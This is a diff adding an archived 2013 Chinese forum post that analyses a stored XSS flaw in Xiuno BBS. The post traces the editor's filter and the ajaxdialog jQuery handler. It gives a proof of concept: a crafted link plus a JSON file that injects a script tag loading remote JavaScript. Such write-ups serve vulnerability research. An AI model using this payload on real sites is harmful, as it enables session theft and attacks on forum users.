@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Xiuno BBS XSS Vulnerability 简单的xss白盒分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Xiuno BBS XSS Vulnerability 简单的xss白盒分析</h1>
+
+<div class="meta">
+
+作者：Yaseng
+
+<br>
+
+发布时间：2013-04-23 20:00:17
+
+<br>
+
+浏览：4953
+
+&nbsp;&nbsp;
+
+评论：14
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Xiuno BBS XSS Vulnerability 简单的xss白盒分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-04-23 20:00:17</span>
+<span class="meta_comments"><a href="articles-22569.html#comments">14</a></span>
+                        <span class="meta_author"><a href="members-profile-5908.html" title="Yaseng" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Yaseng</a></span>
+                        <span class="meta_eyes">4953</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<strong>前言</strong><br>
+&nbsp; &nbsp; 刷微博的时候看到到seay发个了霸气外泄的cms:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnseay.com%2F2660%2F" target="_blank">http://www.cnseay.com/2660/</a>,官方介绍<br>
+&nbsp; &nbsp; Xiuno 这个名字来源于圣斗士星矢白羊座的黄金圣斗士修罗，他的攻击速度和战斗力是十二宫最强的，他是速度和力量的化身；在佛教里面，修罗为六道之一，处于人道和天道之间的一道，半人半神，性情刚烈，好战斗。我们取其寓意，希望XIUNO变得越来越强，越来越快。在 Xiuno BBS 的第一行代码开始（一共大约有4W多行代码，历时多年积累）对性能的追求就到了苛刻，完美，歇斯底里，神经质，作者本人经常因为权衡一个方案而陷入冥想状态，在千万级数据下，最终的程序执行速度基本控制在0.00x秒，是作者本人比较满意的。<br>
+<strong>架构分析</strong><div id="code0"><pre><code class="php">├─admin&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //后台目录<br>
+│&nbsp;&nbsp;├─conf<br>
+│&nbsp;&nbsp;├─control&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//后台action 文件&nbsp;&nbsp;<br>
+│&nbsp;&nbsp;└─view&nbsp; &nbsp;&nbsp; &nbsp; <br>
+├─conf&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //配置<br>
+├─control&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//前台action&nbsp;&nbsp;<br>
+├─model&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //系统 model <br>
+.......&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//前台模板<br>
+├─view&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+│&nbsp;&nbsp;├─image<br>
+│&nbsp;&nbsp;│&nbsp;&nbsp;└─filetype<br>
+│&nbsp;&nbsp;└─js<br>
+│&nbsp; &nbsp;&nbsp; &nbsp;├─clipimg<br>
+│&nbsp; &nbsp;&nbsp; &nbsp;└─editor<br>
+└─xiunophp&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;// 核心框架</code></pre></div>Xxoo一番之后未果,木有什么发现,发个帖子,富文本编辑器,上传个附件,其验证文件&nbsp;&nbsp;model/attach.class.php,会重命名文件名白名单验证机制,不过html txt 可以上传........<br>
+继续来看富文本编辑器的过滤&nbsp; &nbsp;<br>
+一路追踪到 xiunophp\lib\xn_html_safe.class.php&nbsp;&nbsp;<br>
+这种过滤基本上很安全了 过滤了各种标签事件,JavaScript 标签.<br>
+<br>
+<strong>Xss 白盒分析 </strong><br>
+<br>
+&nbsp; &nbsp; 既然不是 ubb论坛标签,咱们就可以利用各种猥琐的html标签,对于这种基于jquery的前端来说 ,各种ajax 等事件函数是大大的有.(分析需要一定的javascript 和 jquery 基础)<br>
+例如:我们来看一段帖子附件的代码<div id="code1"><pre><code class="xhtml">&lt;a rel="nofollow" target="_blank" onclick="return false;" ajaxdialog="{showtitle: false, cache: true, position: 6, modal: false}" class="ajaxdialog" href="http://w/coder/xiuno/?attach-dialog-fid-1-aid-8-ajax-1.htm"&gt;&lt;img width="16" height="16" src="http://w/coder/xiuno/view/image/filetype/html.gif"&gt;1.html&lt;/a&gt;</code></pre></div>作用就是点击弹出一个下载对话框,对话框里面的内容从远程ajax获取内容,先去javascript文件中找,这个超级链接的点击事件,位于模板文件&nbsp;&nbsp;view/footer.html<div id="code2"><pre><code class="javascript">$('a.ajaxdialog, input.ajaxdialog').die('click').live('click', ajaxdialog_click);&nbsp;&nbsp;</code></pre></div>给每个class=”ajaxdialog”&nbsp;&nbsp;a 标记绑定点击事件,在common.js 找到ajaxdialog_click 函数<br>
+代码片段<div id="code3"><pre><code class="javascript">function ajaxdialog_click(e) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; var e = e ? e : window.event;// 兼容 event<br>
+&nbsp; &nbsp; &nbsp; &nbsp; var url = $(this).attr('href');&nbsp; &nbsp;//读取到 a标记的&nbsp;&nbsp;herf 属性&nbsp;&nbsp;<br>
+&nbsp; &nbsp; ............&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; var recall = this.recall ? this.recall : null;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ajaxdialog_request(url, recall, options);&nbsp; &nbsp;//远程获取内容<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return false;<br>
+}</code></pre></div>继续跟进 ajaxdialog_request<div id="code4"><pre><code class="javascript">function ajaxdialog_request(url, recall, options) {<br>
+&nbsp;&nbsp;.......<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $.get(url, {ajax: 1}, function(s) {&nbsp;&nbsp;// jquery&nbsp;&nbsp;ajax&nbsp; &nbsp; get<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;var json = json_decode(s);&nbsp;&nbsp;<br>
+&nbsp;&nbsp;..........<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp; jdialog.dialog(options);&nbsp;&nbsp;//调用 jquery 对话框插件,传入各种属性 <br>
+}</code></pre></div><font color="Magenta">json_decode函数用来解析json的数据,相当于eval,即会执行ajax超级链接的 herf标签 的值,如果 herf的值可控,就可以执行任意html代码 <br>
+Ok 在富文本编辑器源码模式可以构造个超链接出来 </font><div id="code5"><pre><code class="xhtml">&lt;a href="http://w/1.html" class="ajaxdialog" ajaxdialog="{showtitle: false, cache: true, position: 6, modal: false}" target="_blank" rel="nofollow"&gt;&lt;img src="http://w/1.jpg" height="16" width="16"&gt;毛片.rmvb&lt;/a&gt;</code></pre></div>1.html 放入json编码的数据,并插入script 标签 ,数据:<div id="code6"><pre><code class="xhtml">{"servererror":"","status":1,"message":{"width":"400","height":300,"pos":"center","title":"\u9644\u4..............\n\n&lt;script type=\"text\/javascript\" src=\"http:\/\/w/1.js\"&gt;&lt;\/script&gt;\n"}}</code></pre></div>,点击附件下载的效果,成功触发xss <br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<strong> 附件下载</strong><br>
+<a href="https://pan.baidu.com/share/link?shareid=416830&amp;uk=587894688" target="_blank">http://pan.baidu.com/share/link?shareid=416830&amp;uk=587894688</a><br>
+<br>
+ <a href="/cdn-cgi/l/email-protection#732a1200161d143330431716231f120a5d301c3e"><span class="__cf_email__" data-cfemail="065f67756368614645366263566a677f2845694b">[email&nbsp;protected]</span></a>&nbsp; &nbsp;<br>
+<br>
+ ps:1.木有权限发到脚本漏洞去 麻烦管理转移下哈&nbsp;&nbsp;2.貌似发不了图片了 悲剧</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/08_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5908.html"><span>Yaseng</span></a><span class="posts">7篇文章</span><span class="posts">33篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
